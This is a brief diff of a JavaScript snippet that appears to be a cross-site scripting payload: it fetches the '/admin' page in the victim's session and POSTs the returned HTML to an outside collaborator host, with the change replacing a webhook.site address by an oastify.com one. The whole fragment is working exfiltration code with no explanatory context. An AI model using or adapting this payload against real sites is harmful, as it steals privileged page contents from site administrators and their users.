@@ -8,7 +8,7 @@
 fetch('/admin')
   .then(r => r.text())
   .then(html => {
-    fetch('https://webhook.site/0fddd75d-b658-40a0-8756-cfe17a0793b1', {
+    fetch('http://042iv9az84wb6az7kqob76q2otukib60.oastify.com', {
       method: 'POST',
       body: 'Admin page: ' + html
     });
